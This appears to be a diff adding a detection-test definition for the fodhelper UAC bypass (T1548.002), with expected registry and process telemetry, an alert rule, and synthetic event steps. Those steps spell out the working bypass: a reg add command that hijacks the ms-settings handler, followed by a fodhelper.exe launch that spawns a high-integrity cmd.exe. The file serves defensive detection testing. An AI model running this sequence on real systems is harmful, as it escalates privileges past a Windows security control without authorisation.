@@ -1,0 +1,49 @@
+id: win-uac-bypass-fodhelper
+name: UAC bypass through fodhelper
+description: Redirects the ms-settings handler in the user's registry hive and starts the auto-elevating fodhelper.exe, which then runs the attacker's command with high integrity.
+technique: T1548.002
+related_techniques: [T1112]
+platform: windows
+references: ["https://attack.mitre.org/techniques/T1548/002/"]
+expected_telemetry:
+  - id: handler-hijack
+    description: The ms-settings shell handler is written in the user hive
+    category: registry_set
+    match:
+      key:
+        TargetObject|contains: \ms-settings\shell\open\command
+  - id: elevated-child
+    description: A process started by fodhelper.exe
+    category: process_creation
+    match:
+      child:
+        ParentImage|endswith: \fodhelper.exe
+expected_detections:
+  - id: uac-bypass
+    description: An alert for the UAC bypass
+    techniques: [T1548.002]
+    severity: high
+synthetic:
+  steps:
+    - event: process
+      ref: reg
+      image: C:\Windows\System32\reg.exe
+      original_file_name: reg.exe
+      command_line: reg add HKCU\Software\Classes\ms-settings\shell\open\command /ve /d "cmd.exe /c echo {marker}" /f
+    - event: registry_set
+      process: reg
+      offset: 0.2
+      data: {TargetObject: 'HKU\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\ms-settings\shell\open\command\(Default)', Details: 'cmd.exe /c echo {marker}'}
+    - event: process
+      ref: fod
+      image: C:\Windows\System32\fodhelper.exe
+      original_file_name: FodHelper.EXE
+      command_line: C:\Windows\System32\fodhelper.exe
+      offset: 1.0
+    - event: process
+      parent: fod
+      image: C:\Windows\System32\cmd.exe
+      original_file_name: Cmd.Exe
+      command_line: cmd.exe /c echo {marker}
+      offset: 1.6
+      data: {IntegrityLevel: High}
